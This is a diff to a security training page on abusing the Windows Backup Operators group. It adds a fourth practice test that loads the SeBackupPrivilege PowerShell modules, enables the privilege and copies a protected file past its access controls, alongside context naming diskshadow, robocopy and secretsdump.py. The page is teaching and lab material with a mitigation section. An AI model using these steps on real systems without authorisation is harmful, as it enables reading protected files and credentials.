@@ -10,7 +10,7 @@
 | **CWE** | [CWE-269](https://cwe.mitre.org/data/definitions/269.html), [CWE-522](https://cwe.mitre.org/data/definitions/522.html) |
 | **Tools** | diskshadow, robocopy, secretsdump.py |
 | **Remediation** | Keep the group empty and use a dedicated backup account. |
-| **Practice** | 3 step-by-step tests |
+| **Practice** | 4 step-by-step tests |
 
 **On this page:** [What it is](#what-it-is) · [Why it works](#why-it-works) · [Commands explained](#commands-explained) · [Tests](#tests) · [Reading the results](#reading-the-results) · [Mitigation](#mitigation)
 
@@ -138,6 +138,39 @@ Each line has the form `user:RID:LM hash:NT hash:::`.
 | LM hash `aad3b435b51404eeaad3b435b51404ee` | Empty. LM hashes are not stored |
 | NT hash `31d6cfe0d16ae931b73c59d7e0c089c0` | Empty password, or a disabled account |
 
+<details>
+<summary><b>Test 4: Copy a file with the SeBackupPrivilege module</b></summary>
+
+**Goal:** Use the privilege from PowerShell when robocopy is not suitable.
+
+**Method:** The module switches the privilege on and copies the file with the backup flag.
+
+**Steps**
+
+1. Load both files in an elevated terminal:
+
+```powershell
+Import-Module .\SeBackupPrivilegeUtils.dll
+Import-Module .\SeBackupPrivilegeCmdLets.dll
+```
+
+2. Switch on the privilege and check it:
+
+```powershell
+Set-SeBackupPrivilege
+Get-SeBackupPrivilege
+```
+
+3. Copy an agreed file:
+
+```powershell
+Copy-FileSeBackupPrivilege C:\Protected\file.txt C:\Test\file.txt
+```
+
+4. Delete the copy after the test.
+
+</details>
+
 ## Mitigation
 
 - Keep the group empty and review it often.
@@ -146,4 +179,4 @@ Each line has the form `user:RID:LM hash:NT hash:::`.
 
 ---
 
-Previous: [SeTakeOwnershipPrivilege](07-setakeownership.md) | Next: [Event Log Readers](09-event-log-readers.md)
+Previous: [Windows built-in groups](10-built-in-groups.md) | Next: [Event Log Readers](12-event-log-readers.md)
